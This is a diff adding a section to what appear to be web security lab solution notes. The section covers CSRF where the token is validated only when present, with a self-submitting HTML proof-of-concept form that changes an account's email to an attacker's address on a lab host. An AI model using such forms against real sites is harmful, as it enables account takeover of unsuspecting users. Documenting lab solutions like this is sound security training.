@@ -474,6 +474,24 @@ In the PoC: set the form's `csrf=fake` and inject the cookie before submitting:
 
 ---
 
+### CSRF where token validation depends on token being present
+
+**Methodology:** The server validates the `csrf` token only when it's present — omit the parameter entirely and the request is accepted. Build a CSRF PoC with no `csrf` field.
+
+**Payload(s):**
+
+PoC form (no csrf parameter):
+```
+<form method="POST" action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email">
+  <input type="hidden" name="email" value="pwned@evil.net">
+</form>
+<script>
+  document.forms[0].submit();
+</script>
+```
+
+---
+
 ## OAuth authentication
 
 ### OAuth account hijacking via redirect_uri
